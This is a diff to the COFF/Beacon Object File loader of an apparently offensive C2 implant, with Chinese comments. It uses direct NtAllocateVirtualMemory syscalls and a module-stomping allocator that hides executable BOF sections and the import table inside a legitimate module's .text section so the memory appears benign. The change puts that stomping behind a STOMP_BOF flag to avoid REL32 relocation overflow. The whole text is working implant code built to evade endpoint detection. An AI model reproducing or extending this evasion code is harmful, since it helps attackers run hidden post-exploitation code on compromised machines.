@@ -211,8 +211,14 @@ bool AllocateSections(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* mapSe
 		/* 可执行段优先从"被踩踏的合法模块"的 .text 里切（仅 USE_MODULE_STOMPING 生效），
 		   切不到再退回私有 VirtualAlloc —— 行为不变，只是内存归属更像正常程序。 */
 		mapSections[i] = NULL;
+#ifdef STOMP_BOF
+		/* 注意：COFF 里有指向 kernel32/kernelbase 的 REL32 重定位，
+		   而踩踏模块（如 mfreadwrite @0x7ff8...）与 kernel32(@0x7ffd...) 相距 >4GB，
+		   直接把 BOF 段放进踩踏区会让 REL32 越界（实测：bof: rel32 out of range）。
+		   所以默认不用踩踏区承载 BOF；需要时加 -DSTOMP_BOF 自行承担这个限制。 */
 		if (pSection->Characteristics & IMAGE_SCN_MEM_EXECUTE)
 			mapSections[i] = (char*)StompAlloc(pSection->SizeOfRawData);
+#endif
 		if (!mapSections[i])
 			mapSections[i] = (char*)ApiWin->VirtualAlloc(NULL, pSection->SizeOfRawData, MEM_COMMIT | MEM_RESERVE, prot);
 		if (!mapSections[i] && pSection->SizeOfRawData)
@@ -398,7 +404,14 @@ Packer* ObjectExecute(ULONG taskId, char* targetFuncName, unsigned char* coffFil
 
 	szMf = MAP_FUNCTIONS_SIZE;
 	mapFunctions = NULL;
-	NtAllocateVirtualMemory_SYSCALL(NtCurrentProcess(), (PVOID*)&mapFunctions, 0, &szMf, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+
+	/* 开了 module stomping 时，导入函数表必须和踩踏段同域分配：
+	   否则两边相距 >4GB，所有 REL32 重定位都会越界（会打印 rel32 out of range）。 */
+#ifdef STOMP_BOF
+	mapFunctions = (LPVOID*)StompAlloc(MAP_FUNCTIONS_SIZE);
+#endif
+	if (!mapFunctions)
+		NtAllocateVirtualMemory_SYSCALL(NtCurrentProcess(), (PVOID*)&mapFunctions, 0, &szMf, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 	if (!mapFunctions) {
 		BeaconOutput(BOF_ERROR_ALLOC, NULL, 0);
 		goto RET;
